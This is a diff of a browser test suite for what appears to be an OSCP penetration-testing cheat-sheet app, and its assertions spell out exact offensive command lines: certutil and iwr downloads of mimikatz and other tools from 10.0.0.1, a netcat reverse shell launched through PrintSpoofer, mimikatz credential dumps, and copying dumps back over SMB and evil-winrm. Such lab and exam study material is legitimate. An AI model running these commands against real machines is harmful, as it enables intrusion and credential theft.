@@ -67,17 +67,23 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     v = view('A shell on the box', 'ps')
     chk('shell route: no SHELL step, proof first, one cmd /c line for either shell', v['secs'][:2] == ['PROOF', 'DUMP'] and v['steps'][0][1].startswith('cmd /c "type C:') and 'proof.txt &' in v['steps'][0][1]
         and sum('proof.txt &' in c for c in v['all']) == 1, str(v['secs']) + str(v['steps'][:1]))
-    chk('shell route + PowerShell: mimikatz via iwr, no certutil, no cmd & chains on the box',
-        any(c.startswith('iwr ') and 'mimikatz' in c for c in v['all']) and not any('certutil' in c for c in v['all']), str([c[:30] for c in v['all']]))
+    # 2026-12-12: every on-box line is cmd /c and stages in %TEMP%, so PowerShell and cmd share one chain
+    chk('shell route + PowerShell: the same cmd /c chain - certutil, curl and iwr into %TEMP%, no PowerShell-only twin',
+        'cmd /c "certutil -urlcache -f http://10.0.0.1:8081/mimikatz.exe %TEMP%\\mk.exe"' in v['all']
+        and 'cmd /c "powershell -c iwr http://10.0.0.1:8081/mimikatz.exe -OutFile %TEMP%\\mk.exe"' in v['all']
+        and not any(c.startswith('iwr ') for c in v['all']), str([c[:30] for c in v['all']]))
     chk('PowerShell pulls the hives with evil-winrm download', any(c.startswith('download ') for c in v['all']))
     v = view('A shell on the box', 'cmd')
     chk('shell route + cmd: certutil, and the hives go back over an authenticated SMB share',
-        any(c.startswith('certutil') for c in v['all']) and any(c.startswith('impacket-smbserver') and '-username' in c for c in v['all']) and not any(c.startswith('download ') for c in v['all']))
+        any(c.startswith('cmd /c "certutil') for c in v['all']) and any(c.startswith('impacket-smbserver') and '-username' in c for c in v['all']) and not any(c.startswith('download ') for c in v['all']))
     # ── v9: mimikatz logs to mk.txt, each route takes the file back, upload to Loot ──
-    chk('mimikatz logs the run to mk.txt so you can take the file', any('mk.exe' in c and 'log C:' in c and 'mk.txt' in c for c in v['all']), str([c for c in v['all'] if 'mk.exe' in c]))
-    chk('cmd route takes mk.txt back over the SMB share', any('mk.txt' in c and c.startswith('net use') for c in v['all']))
+    chk('mimikatz output goes to %TEMP%\\mk.txt so you can take the file (no quoted log argument)',
+        any(c.startswith('cmd /c "%TEMP%\\mk.exe privilege::debug') and c.endswith('exit > %TEMP%\\mk.txt"') for c in v['all']), str([c for c in v['all'] if 'mk.exe' in c]))
+    chk('cmd route takes mk.txt back over the SMB share', any('mk.txt' in c and c.startswith('cmd /c "net use') for c in v['all']))
     v_ps = view('A shell on the box', 'ps')
-    chk('ps route takes mk.txt back with evil-winrm download', any(c == 'download C:/Windows/Temp/mk.txt' for c in v_ps['all']))
+    chk('ps route: echo %TEMP%, then evil-winrm download from that path with forward slashes',
+        'download C:/Users/<USER>/AppData/Local/Temp/mk.txt' in v_ps['all']
+        and v_ps['all'][v_ps['all'].index('download C:/Users/<USER>/AppData/Local/Temp/mk.txt') - 1] == 'cmd /c "echo %TEMP%"', str(v_ps['all']))
     v_rdp = view('RDP session on the box', 'cmd')
     chk('RDP route copies mk.txt to the shared drive', any('mk.txt' in c and 'tsclient' in c for c in v_rdp['all']), str([c for c in v_rdp['all'] if 'mk.txt' in c]))
     chk('every mimikatz route ends with an Upload mk.txt to Loot step',
@@ -216,15 +222,16 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     cmds = [c for _, c in prim]
     chk('the evil-winrm route reads proxy, http, connect, iwr, file check, kill, start, check, autoroute, verify',
         cmds[0].startswith('sudo ligolo-proxy') and 'http.server 8081' in cmds[1] and cmds[2].startswith('evil-winrm')
-        and cmds[3].startswith('iwr') and cmds[4] == 'cmd /c "if exist C:\\Windows\\Temp\\agent.exe (echo OK) else (echo MISSING)"' and 'Stop-Process' in cmds[5] and cmds[6].startswith('Start-Process')
+        and cmds[3].startswith('cmd /c "powershell -c iwr http') and cmds[3].endswith('/agent.exe -OutFile %TEMP%\\agent.exe"')
+        and cmds[4] == 'cmd /c "if exist %TEMP%\\agent.exe (echo OK) else (echo MISSING)"' and 'Stop-Process' in cmds[5] and cmds[6].startswith('Start-Process -FilePath $env:TEMP\\agent.exe')
         and cmds[7] == 'Get-Process agent' and cmds[8] == 'autoroute' and cmds[9].startswith('nmap'), str([c[:30] for c in cmds]))
     chk('no other route leaks into the evil-winrm view',
-        not any(c.startswith(('certutil', 'smbclient', 'scp ', 'impacket-wmiexec', 'taskkill')) for c in cmds), str([c[:20] for c in cmds]))
+        not any(c.startswith(('certutil', 'cmd /c "certutil', 'smbclient', 'scp ', 'impacket-wmiexec', 'taskkill')) for c in cmds), str([c[:20] for c in cmds]))
     heads = js("return [...document.querySelectorAll('" + C + " .wf-section')].map(h=>h.textContent)")
     chk('each section heading appears once, in order', heads == ['KALI SETUP', 'UPLOAD', 'RUN', 'TUNNEL', 'VERIFY'], str(heads))
     folds = js("return [...document.querySelectorAll('" + C + " .fallback-wrap')].map(d=>[d.open,d.querySelector('.fallback-sum').textContent,d.querySelectorAll('.cmd-block').length])")
     chk('two fallback folds: the upload one and the tunnel one, both collapsed',
-        len(folds) == 2 and not folds[0][0] and not folds[1][0] and folds[0][2] == 1 and folds[1][2] == 3, str(folds))
+        len(folds) == 2 and not folds[0][0] and not folds[1][0] and folds[0][2] == 2 and folds[1][2] == 3, str(folds))
     chk('fallbacks carry no step number', js("return document.querySelectorAll('" + C + " .fallback-wrap .step-no').length") == 0)
     chk('the tunnel fold holds the manual lines with an <iface> placeholder, nothing on the main path',
         js("return [...document.querySelectorAll('" + C + " .fallback-wrap')][1].textContent.includes(\"'<iface>'\")")
@@ -386,18 +393,20 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     chk('Potato card defaults to evil-winrm from the box', v['on'] == ['evil-winrm'], str(v['on']))
     chk('evil-winrm: check spooler, Kali, certutil downloads, PrintSpoofer -c callback',
         v['secs'] == ['CHECK', 'KALI', 'DOWNLOAD', 'RUN', 'NO SHELL BACK'] and 'sc.exe query spooler' in v['steps']
-        and 'sudo rlwrap nc -lvnp 443' in v['steps'] and any(c.startswith('certutil') and 'PrintSpoofer' in c for c in v['steps'])
-        and any('ps.exe -c "' in c for c in v['steps']), str(v['secs']) + str(v['steps']))
-    chk('evil-winrm: iwr is the fallback, no -i step, no tsclient copies',
-        any(c.startswith('iwr ') for c in v['all']) and not any(c.startswith('iwr ') for c in v['steps'])
-        and not any(' -i -c ' in c or 'tsclient' in c for c in v['all']), str([c[:30] for c in v['all']]))
-    chk('no && chaining in the run steps and the whoami proof is two lines', 'type C:\\Windows\\Temp\\sys.txt' in v['steps']
-        and not any('&&' in c and 'net user' not in c and 'http.server' not in c for c in v['all']))
+        and 'sudo rlwrap nc -lvnp 443' in v['steps'] and any(c.startswith('cmd /c "certutil') and 'PrintSpoofer' in c and '%TEMP%\\ps.exe' in c for c in v['steps'])
+        and v['steps'].index('cmd /c "%TEMP%\\ps.exe -c %TEMP%\\r.bat"') == v['steps'].index('cmd /c "echo %TEMP%\\nc.exe 10.0.0.1 443 -e cmd.exe > %TEMP%\\r.bat"') + 1, str(v['secs']) + str(v['steps']))
+    chk('evil-winrm: iwr is the fallback, no -i step, no tsclient copies, no inner quotes on any on-box line',
+        any(c.startswith('cmd /c "powershell -c iwr ') for c in v['all']) and not any('iwr ' in c for c in v['steps'])
+        and not any(' -i -c ' in c or 'tsclient' in c for c in v['all'])
+        and not any(c.startswith('cmd /c "') and '"' in c[8:-1] for c in v['all']), str([c[:30] for c in v['all']]))
+    chk('no && chaining anywhere on the card, the whoami proof writes into %TEMP% and is read back with type',
+        'cmd /c "type %TEMP%\\sys.txt"' in v['steps'] and 'cmd /c "echo whoami ^> %TEMP%\\sys.txt > %TEMP%\\w.bat"' in v['steps']
+        and not any('&&' in c and 'http.server' not in c for c in v['all']))
     js("setAccessChoice('v3-sa-39','RDP');renderAll()"); page.wait_for_timeout(600)
     v = pview()
     chk('RDP: tsclient copies replace the downloads, ps.exe -i -c cmd is the run step, no listener',
-        any('tsclient' in c for c in v['steps']) and not any(c.startswith('certutil') for c in v['steps'])
-        and 'C:\\Windows\\Temp\\ps.exe -i -c cmd' in v['steps'] and not any('nc -lvnp' in c for c in v['all']), str(v['steps']))
+        any('tsclient' in c for c in v['steps']) and not any('certutil' in c for c in v['steps'])
+        and 'cmd /c "%TEMP%\\ps.exe -i -c cmd"' in v['steps'] and not any('nc -lvnp' in c for c in v['all']), str(v['steps']))
     chk('no bare "nc -lvnp 443" left anywhere - every 443 listener runs as root with rlwrap',
         not js("return JSON.stringify(data).match(/(^|[^ a-z])nc -lvnp 443/)"))
     js("localStorage.removeItem('oscp-atlas-access');localStorage.removeItem('oscp-atlas-lastroute');setLastRoute('');save();fields()")
@@ -503,11 +512,11 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     chk('the sectioned card still shows its install warning', 'Not in stock Kali' in js("return document.querySelector('.task-card[data-id=\"v3-sa-37\"] .cmd-list').textContent"))
     p = rv('v3-sa-39')
     chk('Potato card on RDP: Remmina primary, copies, a ps/gp file check before ps.exe -i',
-        p['on'] == ['RDP'] and '' in p['steps'] and p['steps'].index('cmd /c "for %f in (ps.exe gp.exe) do @if exist C:\\Windows\\Temp\\%f (echo OK %f) else (echo MISSING %f)"') < p['steps'].index('C:\\Windows\\Temp\\ps.exe -i -c cmd'), str(p['steps']))
+        p['on'] == ['RDP'] and '' in p['steps'] and p['steps'].index('cmd /c "for %f in (ps.exe gp.exe) do @if exist %TEMP%\\%f (echo OK %f) else (echo MISSING %f)"') < p['steps'].index('cmd /c "%TEMP%\\ps.exe -i -c cmd"'), str(p['steps']))
     js("setAccessChoice('v3-sa-39','evil-winrm');renderAll()"); page.wait_for_timeout(500)
     p = rv('v3-sa-39')
-    chk('Potato card on evil-winrm: the nc.exe check sits right before PrintSpoofer',
-        p['steps'][p['steps'].index('C:\\Windows\\Temp\\ps.exe -c "C:\\Windows\\Temp\\nc.exe 10.0.0.1 443 -e cmd.exe"') - 1].startswith('cmd /c "for %f in (nc.exe'), str(p['steps']))
+    chk('Potato card on evil-winrm: the nc.exe check, then the r.bat line, then PrintSpoofer',
+        p['steps'][p['steps'].index('cmd /c "%TEMP%\\ps.exe -c %TEMP%\\r.bat"') - 2].startswith('cmd /c "for %f in (nc.exe'), str(p['steps']))
     bad = js("""const T=/certutil -urlcache|iwr |Invoke-WebRequest|tsclient/;
       return data.filter(i=>['v3-sa-37','v3-sa-39','v3-sa-42c','v3-sa-42d','v3-ad-1','v3-shell-2','v3-sa-postwin','v3-sa-postwin-standalone','v3-pivot-0'].includes(i.id))
         .filter(i=>{const L=(i.commands||[]).concat(i.alternatives||[]);
@@ -525,8 +534,8 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
           fold:[...c.querySelectorAll('.fallback-wrap .cmd-block')].filter(b=>!b.classList.contains('access-hide')).map(b=>b.querySelector('code.cmd-code').textContent)}""")
     chk('reverse-shell box: post-ex defaults to the cmd shell', (pc['shell'] or '').startswith('cmd'), str(pc['shell']))
     chk('cmd download fallbacks: curl -o (never -OutFile) and powershell -c iwr, no bare iwr',
-        any(c.startswith('curl ') and ' -o C:' in c and '-OutFile' not in c for c in pc['fold'])
-        and any(c.startswith('powershell -c "iwr') for c in pc['fold']) and not any(c.startswith('iwr ') for c in pc['fold']), str(pc['fold'][:6]))
+        any(c.startswith('cmd /c "curl ') and ' -o %TEMP%' in c and '-OutFile' not in c for c in pc['fold'])
+        and any(c.startswith('cmd /c "powershell -c iwr') for c in pc['fold']) and not any(c.startswith('iwr ') for c in pc['fold']), str(pc['fold'][:6]))
     js("localStorage.removeItem('oscp-atlas-access');localStorage.removeItem('oscp-atlas-lastroute');localStorage.removeItem('oscp-atlas-shell');setLastRoute('');save();fields()")
 
     # ── post-ex tab fixes: link steps, no spray on the AD card, /user: switch survives substitution ──
@@ -540,7 +549,7 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     chk('AD post-ex: open-it-wide, 4 Pivot and 6 Spray & Paths link steps; dump links folded',
         {'Open it wide →', '4 Pivot →', '6 Spray & Paths →', 'Mimikatz reference commands →'} <= set(pe['links']), str(pe['links']))
     chk('AD post-ex: no spray or bloodhound commands left', not any(c.startswith('nxc smb') and '$ALL_IPS' in c or c.startswith('nxc smb 10.') and 'continue-on-success' in c or c.startswith('bloodhound-python') for c in pe['all']), str([c for c in pe['all'] if c.startswith(('nxc','bloodhound'))]))
-    nu = [c for c in pe['all'] if c.startswith('net use')]
+    nu = [c for c in pe['all'] if c.startswith(('net use', 'cmd /c "net use'))]
     chk('"net use ... /user:k k" keeps /user: with an active credential set', nu and '/user:k k' in nu[0] and 'Eric.Example' not in nu[0], str(nu))
     moved = js("return ['v3-ad-6b','v3-adx-6','v3-adx-7'].map(i=>data.find(x=>x.id===i).phase)")
     chk('the three dump reference cards live in Reference: Credential Dumping', moved == ['Reference: Credential Dumping'] * 3, str(moved))
@@ -586,11 +595,11 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     sp = routeview('v3-shell-2', 'PowerShell (evil-winrm)')
     chk('Shells & Payloads on PowerShell: Start-Process and Set-Content, no start /b, echo > run.vbs or mshta; iwr -OutFile',
         any(c.startswith('Start-Process ') for c in sp) and any(c.startswith('Set-Content ') for c in sp)
-        and not any(c.startswith(('start /b', 'echo Set', 'mshta', 'curl ', 'powershell -c "iwr')) for c in sp)
-        and any(c.startswith('iwr http') and '/nc.exe -OutFile' in c for c in sp), str(sp))
+        and not any(c.startswith(('start /b', 'cmd /c "start /b', 'echo Set', 'cmd /c "echo Set', 'mshta', 'powershell -c "iwr')) for c in sp)
+        and any(c.startswith('cmd /c "powershell -c iwr http') and '/nc.exe -OutFile %TEMP%' in c for c in sp), str(sp))
     sc = routeview('v3-shell-2', 'cmd (rev shell)')
     chk('Shells & Payloads on cmd: start /b, echo > run.vbs, curl -o; no Start-Process / Set-Content / bare iwr',
-        any(c.startswith('start /b') for c in sc) and any(c.startswith('echo Set') for c in sc) and any(c.startswith('curl http') for c in sc)
+        any(c.startswith('cmd /c "start /b %TEMP%') for c in sc) and any(c.startswith('cmd /c "echo Set') for c in sc) and any(c.startswith('cmd /c "curl http') for c in sc)
         and not any(c.startswith(('Start-Process', 'Set-Content', 'iwr ')) for c in sc), str(sc))
     kc = routeview('v3-sa-42c', 'cmd (rev shell)')
     chk('kernel exploits on cmd: Get-HotFix / Get-CimInstance only through powershell -c',
